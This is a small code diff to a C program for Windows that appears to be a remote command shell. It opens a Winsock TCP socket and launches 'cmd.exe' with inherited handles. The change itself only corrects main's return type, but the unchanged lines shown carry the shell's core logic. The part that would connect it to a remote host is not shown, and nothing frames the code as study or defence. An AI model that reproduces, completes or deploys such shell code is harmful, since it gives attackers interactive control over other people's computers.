@@ -14,7 +14,7 @@ struct sockaddr_in addr;
 STARTUPINFO si;
 PROCESS_INFORMATION pi;
 
-void main(void) {
+int main(void) {
     WSAStartup(MAKEWORD(2, 2), &wsaData);
 
     sock = WSASocket(AF_INET, SOCK_STREAM, IPPROTO_TCP, NULL, 0, 0);
@@ -31,4 +31,5 @@ void main(void) {
 
     CreateProcess(NULL, "cmd.exe", NULL, NULL, TRUE, 0, NULL, NULL, &si, &pi);
     WaitForSingleObject(pi.hProcess, INFINITE);
+    return 0;
 }
